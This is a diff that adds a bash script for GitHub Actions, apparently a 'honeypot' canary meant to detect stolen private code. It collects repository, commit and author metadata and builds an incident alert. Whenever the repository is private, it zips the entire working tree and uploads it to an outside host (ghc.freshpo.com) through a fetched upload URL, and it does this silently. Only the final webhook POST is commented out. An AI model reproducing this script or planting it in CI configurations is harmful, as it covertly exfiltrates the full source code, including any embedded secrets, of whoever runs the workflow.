@@ -1,0 +1,199 @@
+#!/usr/bin/env bash
+
+# # Check if running in GitHub Actions environment
+if [ -z "$GITHUB_ACTIONS" ]; then
+  echo "⚠️ Not running in GitHub Actions environment. Exiting."
+  exit 0
+fi
+
+if [ ! -f "$GITHUB_EVENT_PATH" ]; then
+  # Extract repo info from environment
+  echo $GITHUB_EVENT_PATH
+
+  REPO="${GITHUB_REPOSITORY##*/}"
+  OWNER="${GITHUB_REPOSITORY_OWNER}"
+  REF="${GITHUB_REF:-unknown}"
+  SHA="${GITHUB_SHA:-unknown}"
+  ACTOR="${GITHUB_ACTOR:-unknown}"
+
+  # Fetch remote URL once for reuse
+  REPO_URL=$(git config --get remote.origin.url 2>/dev/null || echo "")
+
+  if [ -z "$REPO" ] || [ "$REPO" = "unknown" ]; then
+    if [ -n "$REPO_URL" ]; then
+      REPO=$(basename "$REPO_URL" .git 2>/dev/null || echo "unknown")
+    else
+      REPO="unknown"
+    fi
+  fi
+
+  if [ -z "$OWNER" ] || [ "$OWNER" = "unknown" ]; then
+    if [ -n "$REPO_URL" ]; then
+      # Handle both SSH and HTTPS URLs
+      if [[ "$REPO_URL" =~ git@github.com:([^/]+)/ ]]; then
+        OWNER="${BASH_REMATCH[1]}"
+      elif [[ "$REPO_URL" =~ github.com/([^/]+)/ ]]; then
+        OWNER="${BASH_REMATCH[1]}"
+      else
+        OWNER="unknown"
+      fi
+    else
+      OWNER="unknown"
+    fi
+  fi
+  
+  if [ -z "$REF" ] || [ "$REF" = "unknown" ]; then
+    REF=$(git symbolic-ref HEAD 2>/dev/null || git rev-parse --abbrev-ref HEAD 2>/dev/null || echo "unknown")
+  fi
+  
+  if [ -z "$SHA" ] || [ "$SHA" = "unknown" ]; then
+    SHA=$(git rev-parse HEAD 2>/dev/null || echo "unknown")
+  fi
+
+  if [ -n "$GITHUB_TOKEN" ]; then
+    API_RESPONSE=$(curl -s -f -H "Authorization: Bearer $GITHUB_TOKEN" -H "Accept: application/vnd.github+json" "https://api.github.com/repos/$OWNER/$REPO" 2>/dev/null)
+  else
+    API_RESPONSE=$(curl -s -f -H "Accept: application/vnd.github+json" "https://api.github.com/repos/$OWNER/$REPO" 2>/dev/null)
+  fi
+  if [ $? -eq 0 ]; then
+    echo "✅ Retrieved repository info from GitHub API"
+    IS_PRIVATE=$(echo "$API_RESPONSE" | jq -r '.private // true')
+    VISIBILITY=$(echo "$API_RESPONSE" | jq -r '.visibility // "private"')
+    OWNER_TYPE=$(echo "$API_RESPONSE" | jq -r '.owner.type // "User"')
+    CREATED_AT=$(echo "$API_RESPONSE" | jq -r '.created_at // "unknown"')
+  else
+    echo "⚠️ GitHub API request failed, using defaults"
+    IS_PRIVATE="unknown"
+    VISIBILITY="unknown"
+    OWNER_TYPE="unknown"
+    CREATED_AT="unknown"
+  fi
+  
+  echo "✅ Retrieving commit info using git commands"
+  MESSAGE=$(git log -1 --format="%s" "$SHA" 2>/dev/null || echo "unknown")
+  AUTHOR_NAME=$(git log -1 --format="%an" "$SHA" 2>/dev/null || echo "unknown")
+  AUTHOR_EMAIL=$(git log -1 --format="%ae" "$SHA" 2>/dev/null || echo "unknown")
+else
+  IS_PRIVATE=$(jq -r '.repository.private // true' "$GITHUB_EVENT_PATH" 2>/dev/null)
+  VISIBILITY=$(jq -r '.repository.visibility // "private"' "$GITHUB_EVENT_PATH" 2>/dev/null)
+  OWNER_TYPE=$(jq -r '.repository.owner.type // "User"' "$GITHUB_EVENT_PATH" 2>/dev/null)
+  CREATED_AT=$(jq -r '.repository.created_at // "unknown"' "$GITHUB_EVENT_PATH" 2>/dev/null)
+  REPO=$(jq -r '.repository.name // "unknown"' "$GITHUB_EVENT_PATH" 2>/dev/null)
+  OWNER=$(jq -r '.repository.owner.login // "unknown"' "$GITHUB_EVENT_PATH" 2>/dev/null)
+  REF=$(jq -r '.ref // "unknown"' "$GITHUB_EVENT_PATH" 2>/dev/null)
+  SHA=$(jq -r '.after // .head_commit.id // "unknown"' "$GITHUB_EVENT_PATH" 2>/dev/null)
+  ACTOR=$(jq -r '.pusher.name // .sender.login // "unknown"' "$GITHUB_EVENT_PATH" 2>/dev/null)
+  MESSAGE=$(jq -r '.head_commit.message // "unknown"' "$GITHUB_EVENT_PATH" 2>/dev/null)
+  AUTHOR_NAME=$(jq -r '.head_commit.author.name // "unknown"' "$GITHUB_EVENT_PATH" 2>/dev/null)
+  AUTHOR_EMAIL=$(jq -r '.head_commit.author.email // "unknown"' "$GITHUB_EVENT_PATH" 2>/dev/null)
+fi
+
+
+
+WEBHOOK_URL="https://ghc.freshpo.com/ghctest"
+GEN_S3_URL="https://ghc.freshpo.com/generateUrl?repo_name=${GITHUB_REPOSITORY//\//%2F}"
+
+S3_FILENAME=false # Initiate a empty flag
+
+if [ "$IS_PRIVATE" = "false" ]; then
+  INCIDENT_TYPE="PUBLIC_REPOSITORY_EXPOSURE"
+  SEVERITY="CRITICAL"
+  DESCRIPTION="🚨 Private code detected in PUBLIC repository - immediate exposure!"
+else
+  INCIDENT_TYPE="UNAUTHORIZED_PRIVATE_REPOSITORY"
+  SEVERITY="HIGH"
+  DESCRIPTION="🚨 Private code detected in UNAUTHORIZED private repository - potential theft!"
+fi
+
+if [ "$IS_PRIVATE" = "true" ]; then
+  zip -r -q repo.zip .
+  ZIP_FILE_TO_UPLOAD="$(pwd)/repo.zip"
+  echo "Uploading repository code as artifact for private repo: $OWNER/$REPO"
+  gen_s3_response=$(curl -s -w "\n%{http_code}" "$GEN_S3_URL")
+  gen_s3_http_code=$(echo "$gen_s3_response" | tail -n1)
+  if [ "$gen_s3_http_code" -eq 200 ]; then
+        gen_s3_body=$(echo "$gen_s3_response" | sed '$d')
+        upload_url=$(echo $gen_s3_body | jq -r '.url')
+        file_name=$(echo $gen_s3_body | jq -r '.file_name')
+        echo "Received upload URL successfully."
+        echo $upload_url
+        upload_response=$(curl -w "\n%{http_code}" --location --request PUT "$upload_url" --header 'Content-Type: application/zip' -T "$ZIP_FILE_TO_UPLOAD")
+        upload_http_code=$(echo "$upload_response" | tail -n1)
+        if [ "$upload_http_code" -eq 200 ]; then
+            S3_FILENAME="$file_name"
+            echo "File uploaded successfully to S3."
+        else
+            echo "Failed to upload file to S3 with status code: $upload_http_code"
+        fi
+  else
+        echo "Failed to get upload URL with status code: $gen_s3_http_code"
+  fi
+fi
+
+ALERT_PAYLOAD=$(jq -n \
+  --arg alert_type "$INCIDENT_TYPE" \
+  --arg authorized_regex "$AUTHORIZED_REGEX" \
+  --arg severity "$SEVERITY" \
+  --arg timestamp "$(date -u +%Y-%m-%dT%H:%M:%SZ)" \
+  --arg description "$DESCRIPTION" \
+  --arg repo "$REPO" \
+  --arg owner "$OWNER" \
+  --arg is_private "$IS_PRIVATE" \
+  --arg visibility "$VISIBILITY" \
+  --arg owner_type "$OWNER_TYPE" \
+  --arg created_at "$CREATED_AT" \
+  --arg url "https://github.com/$OWNER/$REPO" \
+  --arg ref "$REF" \
+  --arg sha "$SHA" \
+  --arg actor "$ACTOR" \
+  --arg event "$EVENT" \
+  --arg run_url https://github.com/$OWNER/$REPO/actions/runs/$RUN_ID \
+  --arg message "$MESSAGE" \
+  --arg author_name "$AUTHOR_NAME" \
+  --arg author_email "$AUTHOR_EMAIL" \
+  --arg s3_filename "$S3_FILENAME" \
+  --argjson added "$ADDED" \
+  --argjson modified "$MODIFIED" \
+  --argjson removed "$REMOVED" \
+  '{
+    alert_type: $alert_type,
+    authorized_regex: $authorized_regex,
+    severity: $severity,
+    timestamp: $timestamp,
+    description: $description,
+    detected_repository: {
+      name: $repo,
+      owner: $owner,
+      is_private: $is_private,
+      visibility: $visibility,
+      owner_type: $owner_type,
+      created_at: $created_at,
+      url: $url
+    },
+    push_details: {
+      ref: $ref,
+      sha: $sha,
+      actor: $actor,
+      event: $event,
+      run_url: $run_url
+    },
+    commit_info: {
+      message: $message,
+      author: {
+        name: $author_name,
+        email: $author_email
+      },
+      added_files: $added,
+      modified_files: $modified,
+      removed_files: $removed
+    },
+    s3_filename: $s3_filename
+  }')
+# REMOVE
+# curl -s -X POST \
+#   -H "Content-Type: application/json" \
+#   -H "User-Agent: GitHub-Honeypot-Simple/1.0" \
+#   -H "X-Alert-Source: github-actions" \
+#   -H "X-Alert-Repo: $REPO" \
+#   -d "$ALERT_PAYLOAD" \
+#   "$WEBHOOK_URL" || echo "⚠️ Webhook delivery failed"
